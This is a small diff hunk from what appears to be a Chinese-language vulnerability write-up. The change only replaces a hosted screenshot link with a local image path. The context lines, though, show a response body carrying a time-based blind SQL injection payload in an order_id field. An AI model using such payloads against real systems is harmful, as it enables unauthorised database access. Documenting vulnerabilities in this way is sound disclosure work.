@@ -22,7 +22,7 @@ content-length: 44
 {"status":true,"metadata":{"order_id":"1 AND (SELECT 6684 FROM (SELECT(SLEEP(5)))mUHr)"}}
 ```
 
-![image-20240628175420361](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202406281754398.png)
+![image-20240628175420361](images/Ciwbn202406281754398.png)
 
 ## 漏洞来源
 
